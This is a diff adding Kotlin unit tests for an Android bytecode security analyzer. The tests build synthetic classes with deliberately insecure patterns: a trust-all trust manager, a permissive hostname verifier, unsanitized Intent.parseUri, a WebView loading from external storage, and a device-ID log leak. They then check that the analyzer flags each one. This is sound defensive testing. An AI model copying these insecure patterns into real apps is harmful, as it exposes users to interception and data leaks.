+        // 5. Host instantiating BadTrustManager, SafeTrustManager, BadHostnameVerifier (but NOT UnusedNoopVerifier)
+        val tlsHost = ImmutableClassDef(
+            "Lcom/test/TlsHost;", AccessFlags.PUBLIC.value, "Ljava/lang/Object;", null, null, null, null,
+            listOf(
+                ImmutableMethod(
+                    "Lcom/test/TlsHost;", "setup", emptyList(), "V", AccessFlags.PUBLIC.value, null, null,
+                    ImmutableMethodImplementation(
+                        2,
+                        listOf(
+                            ImmutableInstruction21c(Opcode.NEW_INSTANCE, 0, ImmutableTypeReference("Lcom/test/BadTrustManager;")),
+                            ImmutableInstruction35c(Opcode.INVOKE_DIRECT, 1, 0, 0, 0, 0, 0, badTmInit),
+                            ImmutableInstruction21c(Opcode.NEW_INSTANCE, 0, ImmutableTypeReference("Lcom/test/SafeTrustManager;")),
+                            ImmutableInstruction35c(Opcode.INVOKE_DIRECT, 1, 0, 0, 0, 0, 0, safeTmInit),
+                            ImmutableInstruction21c(Opcode.NEW_INSTANCE, 0, ImmutableTypeReference("Lcom/test/BadHostnameVerifier;")),
+                            ImmutableInstruction35c(Opcode.INVOKE_DIRECT, 1, 0, 0, 0, 0, 0, badHvInit),
+                            ImmutableInstruction10x(Opcode.RETURN_VOID)
+                        ),
+                        null, null
+                    )
+                )
+            )
+        )
+
+        val classes = buildDexClasses(badTm, safeTm, unusedNoop, badHv, tlsHost)
+        val eng = testEngine(classes)
+        val deep = DeepBytecodeSecurityAnalyzer(eng)
+        for (c in classes.values) {
+            deep.process(c, MethodContext.buildForClass(c, eng))
+        }
+        assertThat(deep.finalizeAndGetResults().map { "${it.sourceClass}:${it.category}" }).containsExactly(
+            "Lcom/test/BadTrustManager;:INSECURE_TRUST_MANAGER",
+            "Lcom/test/BadHostnameVerifier;:INSECURE_HOSTNAME_VERIFIER"
+        )
+
+        // 6. WebViewClient.shouldOverrideUrlLoading Intent.parseUri: unsanitized -> flag; getPackage() validated -> clean
+        val unsafeParseUri = listOf(
+            ImmutableInstruction11n(Opcode.CONST_4, 0, 1),
+            ImmutableInstruction35c(Opcode.INVOKE_STATIC, 2, 3, 0, 0, 0, 0, parseUri),
+            ImmutableInstruction11x(Opcode.MOVE_RESULT_OBJECT, 1),
+            ImmutableInstruction35c(Opcode.INVOKE_VIRTUAL, 2, 2, 1, 0, 0, 0, startActivity),
+            ImmutableInstruction10x(Opcode.RETURN_VOID)
+        )
+        val safeParseUri = listOf(
+            ImmutableInstruction11n(Opcode.CONST_4, 0, 1),
+            ImmutableInstruction35c(Opcode.INVOKE_STATIC, 2, 3, 0, 0, 0, 0, parseUri),
+            ImmutableInstruction11x(Opcode.MOVE_RESULT_OBJECT, 1),
+            ImmutableInstruction35c(Opcode.INVOKE_VIRTUAL, 1, 1, 0, 0, 0, 0, getPackage),
+            ImmutableInstruction11x(Opcode.MOVE_RESULT_OBJECT, 0),
+            ImmutableInstruction35c(Opcode.INVOKE_VIRTUAL, 2, 2, 1, 0, 0, 0, startActivity),
+            ImmutableInstruction10x(Opcode.RETURN_VOID)
+        )
+        // 7. WebView external storage file:// load -> flag; bundled android_asset -> clean
+        val extWebLoad = listOf(
+            ImmutableInstruction21c(Opcode.CONST_STRING, 0, ImmutableStringReference("file:///sdcard/index.html")),
+            ImmutableInstruction35c(Opcode.INVOKE_VIRTUAL, 2, 1, 0, 0, 0, 0, loadUrl),
+            ImmutableInstruction10x(Opcode.RETURN_VOID)
+        )
+        val assetWebLoad = listOf(
+            ImmutableInstruction21c(Opcode.CONST_STRING, 0, ImmutableStringReference("file:///android_asset/index.html")),
+            ImmutableInstruction35c(Opcode.INVOKE_VIRTUAL, 2, 1, 0, 0, 0, 0, loadUrl),
+            ImmutableInstruction10x(Opcode.RETURN_VOID)
+        )
+
+        val detector = SecurityPatternDetector(testEngine())
+        detector.processMethod("Lcom/test/BadWvc;", "shouldOverrideUrlLoading", unsafeParseUri, isProvider = false)
+        detector.processMethod("Lcom/test/SafeWvc;", "shouldOverrideUrlLoading", safeParseUri, isProvider = false)
+        detector.processMethod("Lcom/test/ExtWebAct;", "onCreate", extWebLoad, isProvider = false)
+        detector.processMethod("Lcom/test/AssetWebAct;", "onCreate", assetWebLoad, isProvider = false)
+        assertThat(detector.getResults().map { "${it.sourceClass}:${it.category}" }).containsExactly(
+            "Lcom/test/BadWvc;:UNSAFE_INTENT_URI_SCHEME",
+            "Lcom/test/ExtWebAct;:WEBVIEW_EXTERNAL_STORAGE_LOAD"
+        )
+    }
+
+    @Test
+    fun `ReflectionResolver invalidates escaped StringBuffer passed to Formatter so sensitive Log leak is not suppressed`() {
+        val getDeviceId = ImmutableMethodReference("Landroid/telephony/TelephonyManager;", "getDeviceId", emptyList(), "Ljava/lang/String;")
+        val sbInit = ImmutableMethodReference("Ljava/lang/StringBuffer;", "<init>", emptyList(), "V")
+        val sbToString = ImmutableMethodReference("Ljava/lang/StringBuffer;", "toString", emptyList(), "Ljava/lang/String;")
+        val fmtInit = ImmutableMethodReference("Ljava/util/Formatter;", "<init>", listOf("Ljava/lang/Appendable;"), "V")
+        val fmtFormat = ImmutableMethodReference(
+            "Ljava/util/Formatter;", "format",
+            listOf("Ljava/lang/String;", "[Ljava/lang/Object;"), "Ljava/util/Formatter;"
+        )
+        val logI = ImmutableMethodReference("Landroid/util/Log;", "i", listOf("Ljava/lang/String;", "Ljava/lang/String;"), "I")
+
+        val actCls = ImmutableClassDef(
+            "Lcom/test/FmtLeakAct;", AccessFlags.PUBLIC.value, "Landroid/app/Activity;", null, null, null, null,
+            listOf(
+                ImmutableMethod(
+                    "Lcom/test/FmtLeakAct;", "onCreate",
+                    listOf(ImmutableMethodParameter("Landroid/telephony/TelephonyManager;", null, null)),
+                    "V", AccessFlags.PUBLIC.value, null, null,
+                    ImmutableMethodImplementation(
+                        8, // v0..v5 locals, v6=this, v7=tm
+                        listOf(
+                            ImmutableInstruction35c(Opcode.INVOKE_VIRTUAL, 1, 7, 0, 0, 0, 0, getDeviceId),
+                            ImmutableInstruction11x(Opcode.MOVE_RESULT_OBJECT, 1),
+                            ImmutableInstruction21c(Opcode.NEW_INSTANCE, 2, ImmutableTypeReference("Ljava/lang/StringBuffer;")),
+                            ImmutableInstruction35c(Opcode.INVOKE_DIRECT, 1, 2, 0, 0, 0, 0, sbInit),
+                            ImmutableInstruction21c(Opcode.NEW_INSTANCE, 3, ImmutableTypeReference("Ljava/util/Formatter;")),
+                            ImmutableInstruction35c(Opcode.INVOKE_DIRECT, 2, 3, 2, 0, 0, 0, fmtInit),
+                            ImmutableInstruction11n(Opcode.CONST_4, 4, 1),
+                            ImmutableInstruction22c(Opcode.NEW_ARRAY, 4, 4, ImmutableTypeReference("[Ljava/lang/Object;")),
+                            ImmutableInstruction11n(Opcode.CONST_4, 5, 0),
+                            ImmutableInstruction23x(Opcode.APUT_OBJECT, 1, 4, 5),
+                            ImmutableInstruction21c(Opcode.CONST_STRING, 5, ImmutableStringReference("%s")),
+                            ImmutableInstruction35c(Opcode.INVOKE_VIRTUAL, 3, 3, 5, 4, 0, 0, fmtFormat),
+                            ImmutableInstruction21c(Opcode.CONST_STRING, 4, ImmutableStringReference("TAG")),
+                            ImmutableInstruction35c(Opcode.INVOKE_VIRTUAL, 1, 2, 0, 0, 0, 0, sbToString),
+                            ImmutableInstruction11x(Opcode.MOVE_RESULT_OBJECT, 5),
+                            ImmutableInstruction35c(Opcode.INVOKE_STATIC, 2, 4, 5, 0, 0, 0, logI),
+                            ImmutableInstruction10x(Opcode.RETURN_VOID)
+                        ),
+                        null, null
+                    )
+                )
+            )
+        )
+
+        val classes = buildDexClasses(actCls)
+        val eng = testEngine(classes)
+        val onCreate = classes["Lcom/test/FmtLeakAct;"]!!.methods.first { it.name == "onCreate" }
+        val ctx = requireNotNull(eng.getMethodContext(onCreate))
+        // Buffer escaped into Formatter(buf): resolvedStrings must NOT claim toString() is constant ""
+        assertThat(ctx.resolvedStrings[15]?.get(5)).isNull()
+
+        val analyzer = DeepBytecodeSecurityAnalyzer(eng)
+        for (cls in classes.values) analyzer.process(cls, MethodContext.buildForClass(cls, eng))
+        assertThat(analyzer.finalizeAndGetResults().map { it.category }).contains("SENSITIVE_DATA_LEAK")
+    }
+
     // ==================== Synthetic resources.arsc builder ====================
 
     private data class EntrySpec(
